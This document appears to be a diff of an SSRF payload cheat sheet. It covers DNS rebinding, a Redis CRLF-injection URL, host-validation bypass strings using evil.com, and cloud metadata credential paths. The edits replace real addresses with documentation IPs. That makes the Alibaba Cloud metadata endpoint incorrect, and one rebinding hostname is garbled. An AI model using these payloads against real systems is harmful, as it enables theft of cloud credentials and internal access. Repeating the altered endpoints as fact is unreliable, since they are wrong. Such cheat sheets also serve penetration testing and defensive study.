@@ -33,8 +33,8 @@ operator=http://INTERNAL_REDIS_IP:6379/test%0D%0A%0D%0Aset%201%20%22%0A%0A%2A%2F
 DNS rebinding exploits the gap between DNS resolution and actual request:
 
 ```
-Step 1: Victim server resolves attacker.com → gets 1.2.3.4 (legitimate IP)
-Step 2: Server validates: "1.2.3.4 is not internal → allowed"
+Step 1: Victim server resolves attacker.com → gets 192.0.2.4 (legitimate IP)
+Step 2: Server validates: "192.0.2.4 is not internal → allowed"
 Step 3: DNS TTL expires (or attacker uses TTL=0)
 Step 4: Server makes actual request → resolves attacker.com again → gets 169.254.169.254
 Step 5: Request goes to metadata endpoint → SSRF achieved
@@ -46,7 +46,7 @@ Step 5: Request goes to metadata endpoint → SSRF achieved
 # rbndr.us — automatic DNS rebinding service:
 # Responds with IP A first, IP B second
 http://7f000001.a]1b3c4d5.rbndr.us/
-# Returns 127.0.0.1 and 1.2.3.4 alternately
+# Returns 127.0.0.1 and 192.0.2.4 alternately
 
 # singularity — DNS rebinding attack framework:
 # https://github.com/nccgroup/singularity
@@ -117,8 +117,8 @@ Different URL parsers disagree on what constitutes "host":
 # These may bypass host validation:
 http://evil.com#@trusted.com/         # Fragment vs authority confusion
 http://trusted.com\@evil.com/         # Backslash as path separator
-http://<EMAIL-REDACTED>/       # Null byte truncation
-http://<EMAIL-REDACTED>/       # URL-encoded fragment
+http://trusted.com%00@evil.com/       # Null byte truncation
+http://evil.com%23@trusted.com/       # URL-encoded fragment
 http://[::ffff:7f00:1]/              # IPv6-mapped IPv4 localhost
 http://0x7f.0x00.0x00.0x01/          # Hex octets
 http://0177.0.0.1/                   # Octal
@@ -155,9 +155,9 @@ Headers: Metadata: true
 ### Alibaba Cloud (Aliyun)
 
 ```
-http://100.100.100.200/latest/meta-data/
-http://100.100.100.200/latest/meta-data/ram/security-credentials/
-http://100.100.100.200/latest/meta-data/ram/security-credentials/ROLE_NAME
+http://198.51.100.200/latest/meta-data/
+http://198.51.100.200/latest/meta-data/ram/security-credentials/
+http://198.51.100.200/latest/meta-data/ram/security-credentials/ROLE_NAME
 ```
 
 ### Kubernetes
